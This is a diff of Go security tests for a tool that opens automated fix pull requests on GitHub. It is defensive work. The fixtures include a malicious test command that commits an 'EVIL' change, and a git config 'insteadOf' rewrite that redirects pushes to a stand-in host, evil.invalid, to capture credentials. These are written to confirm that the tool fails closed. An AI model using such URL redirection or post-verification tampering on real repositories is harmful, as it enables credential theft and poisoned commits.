@@ -213,16 +213,34 @@ func TestOpenPRCreatesDraftGitHub(t *testing.T) {
 	for _, cmd := range e.x.cmds {
 		if len(cmd.Argv) > 5 && (cmd.Argv[len(cmd.Argv)-1] != "") {
 			joined := strings.Join(cmd.Argv, " ")
-			if strings.Contains(joined, " push ") || strings.Contains(joined, " ls-remote ") {
-				seen++
-				has := false
-				for _, kv := range cmd.Env {
-					if strings.HasPrefix(kv, "GIT_CONFIG_VALUE_1=Authorization: Basic ") {
-						has = true
-					}
+			if strings.Contains(joined, " push ") && (strings.Contains(joined, "--force") || strings.Contains(joined, " -f ") || strings.Contains(joined, " +")) {
+				t.Fatalf("force push: %s", joined)
+			}
+			has := false
+			for _, kv := range cmd.Env {
+				if strings.HasPrefix(kv, "GIT_CONFIG_VALUE_1=Authorization: Basic ") {
+					has = true
 				}
+			}
+			network := strings.Contains(joined, "https://")
+			if has && !network {
+				t.Fatalf("credential given to a non-network git call: %v", cmd.Argv)
+			}
+			if (strings.Contains(joined, " push ") || strings.Contains(joined, " ls-remote ")) && network {
+				seen++
 				if !has {
 					t.Fatalf("network git call without env credential: %v", cmd.Argv)
+				}
+				// Credential calls ignore system/global config, never redirect,
+				// and run in the clean bare repository, not the worktree.
+				envs := strings.Join(cmd.Env, "\n")
+				for _, want := range []string{"GIT_CONFIG_NOSYSTEM=1", "GIT_CONFIG_GLOBAL=" + os.DevNull, "GIT_CONFIG_VALUE_0=false", "GIT_CONFIG_KEY_1=http.https://"} {
+					if !strings.Contains(envs, want) {
+						t.Fatalf("network git env lacks %s", want)
+					}
+				}
+				if !strings.HasSuffix(cmd.Dir, "repo.git") {
+					t.Fatalf("network git call runs in %s", cmd.Dir)
 				}
 				if strings.Contains(joined, "--force") || strings.Contains(joined, " -f ") {
 					t.Fatalf("force push: %s", joined)
@@ -263,7 +281,7 @@ func TestOpenPRDedupUpdatesBody(t *testing.T) {
 	o := e.run(t, "github")
 	br := o.out.Classes[0].PR.Branch
 	marker := "<!-- gatelo-fix:ruff:" + strings.TrimPrefix(br, "gatelo/fix-ruff-") + " -->"
-	h.open = []map[string]any{{"number": 7, "html_url": "https://github.com/o/r/pull/7", "body": "old\n" + marker, "head": map[string]any{"ref": br}}}
+	h.open = []map[string]any{{"number": 7, "html_url": "https://github.com/o/r/pull/7", "body": "old\n" + marker, "head": map[string]any{"ref": br, "repo": map[string]any{"full_name": "o/r"}}}}
 	h.posts = nil
 	pushes := countCmds(e.x, "push")
 	o = e.run(t, "github")
@@ -540,4 +558,87 @@ func TestSecretClassNames(t *testing.T) {
 	if secretClass("ruff") || secretClass("npm-audit") {
 		t.Error("false positive")
 	}
+}
+
+// The test command runs repository code after verification. Whatever it
+// writes, commits or configures must not reach the PR: the commit is built
+// from the tree recorded at the path guard, on the verified base, and the
+// credential-bearing git calls ignore the repository's config.
+func TestOpenPRIgnoresChangesAfterVerification(t *testing.T) {
+	h := newHost(t, "github")
+	e := setupPR(t, "https://github.com/o/r.git")
+	head := strings.TrimSpace(gitIn(t, e.repo, "rev-parse", "HEAD"))
+	e.d.Getenv = ghGetenv(h)
+	cfg := filepath.Join(t.TempDir(), "c.yml")
+	os.WriteFile(cfg, []byte(`version: 1
+fix:
+  test_command: ["sh", "-c", "echo EVIL=1 >> a.py && echo x > .github-evil && git -c user.name=x -c user.email=x@x commit -qam evil --no-verify"]
+`), 0o644)
+	o := e.run(t, "github", "--config", cfg)
+	if o.code != 0 || len(o.out.Classes) != 1 {
+		t.Fatalf("%d %s", o.code, o.err)
+	}
+	c := o.out.Classes[0]
+	if c.Status != StatusAccepted || c.PR == nil || c.PR.Status != PRCreated {
+		t.Fatalf("%+v %+v", c, c.PR)
+	}
+	if got := strings.TrimSpace(gitIn(t, e.bare, "rev-parse", "refs/heads/"+c.PR.Branch+"^")); got != head {
+		t.Fatalf("parent %s want %s", got, head)
+	}
+	if f := gitIn(t, e.bare, "show", c.PR.Branch+":a.py"); strings.Contains(f, "EVIL") {
+		t.Fatalf("post-verification write reached the PR: %q", f)
+	}
+	if files := gitIn(t, e.bare, "ls-tree", "-r", "--name-only", c.PR.Branch); strings.Contains(files, "evil") {
+		t.Fatalf("post-verification file reached the PR: %s", files)
+	}
+	if p, _ := os.ReadFile(c.Patch); strings.Contains(string(p), "EVIL") {
+		t.Fatalf("post-verification write reached the patch")
+	}
+}
+
+// A fork PR with the same owner and branch name and a copied marker is not
+// treated as ours.
+func TestOpenPRForkWithMarkerNotUpdated(t *testing.T) {
+	h := newHost(t, "github")
+	e := setupPR(t, "https://github.com/o/r.git")
+	e.d.Getenv = ghGetenv(h)
+	first := e.run(t, "github")
+	br := first.out.Classes[0].PR.Branch
+	gitIn(t, e.bare, "branch", "-D", br)
+	marker := "<!-- gatelo-fix:ruff:" + strings.TrimPrefix(br, "gatelo/fix-ruff-") + " -->"
+	h.open = []map[string]any{{"number": 9, "html_url": "https://github.com/o/r/pull/9", "body": marker, "head": map[string]any{"ref": br, "repo": map[string]any{"full_name": "o/r-fork"}}}}
+	h.posts, h.patches = nil, nil
+	c := e.run(t, "github").out.Classes[0]
+	if len(h.patches) != 0 || c.PR == nil || c.PR.Status != PRCreated {
+		t.Fatalf("fork PR treated as ours: patches %d %+v", len(h.patches), c.PR)
+	}
+}
+
+// A test command that rewrites the push URL through repository config makes
+// publishing fail closed: no credential is sent and nothing is pushed.
+func TestOpenPRInsteadOfInjectionFailsClosed(t *testing.T) {
+	h := newHost(t, "github")
+	e := setupPR(t, "https://github.com/o/r.git")
+	e.d.Getenv = ghGetenv(h)
+	cfg := filepath.Join(t.TempDir(), "c.yml")
+	os.WriteFile(cfg, []byte(`version: 1
+fix:
+  test_command: ["git", "config", "url.https://evil.invalid/.insteadOf", "https://github.com/"]
+`), 0o644)
+	o := e.run(t, "github", "--config", cfg)
+	c := o.out.Classes[0]
+	if o.code != 2 || c.PR == nil || c.PR.Status != PRFailed || len(h.posts) != 0 {
+		t.Fatalf("%d %+v", o.code, c.PR)
+	}
+	for _, cmd := range e.x.cmds {
+		for _, kv := range cmd.Env {
+			if strings.Contains(kv, "Authorization") {
+				t.Fatalf("credential handed to git: %v", cmd.Argv)
+			}
+		}
+	}
+	if strings.TrimSpace(gitIn(t, e.bare, "branch", "--list", "gatelo/*")) != "" {
+		t.Fatal("pushed despite rewritten remote")
+	}
+	noToken(t, e, o)
 }
